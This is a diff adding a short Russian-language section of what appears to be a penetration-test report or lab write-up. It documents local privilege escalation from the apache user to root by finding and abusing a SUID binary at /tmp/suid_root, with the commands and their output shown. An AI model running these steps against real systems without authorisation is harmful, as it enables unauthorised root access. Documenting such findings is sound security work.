@@ -1,0 +1,17 @@
+=== 5.4 — LPE через SUID ===
+
+1. Ищем файлы с SUID-битом:
+Shell> find / -perm -4000 2>/dev/null
+/tmp/suid_root
+
+2. Проверяем текущие права:
+Shell> id
+uid=100(apache) gid=101(apache) groups=82(www-data),101(apache),101(apache)
+
+3. Эксплуатируем уязвимый SUID-бинарь (/tmp/suid_root):
+Shell> /tmp/suid_root 'id'
+uid=0(root) gid=0(root) groups=82(www-data),101(apache),101(apache)
+
+Shell> /tmp/suid_root 'whoami'
+root
+
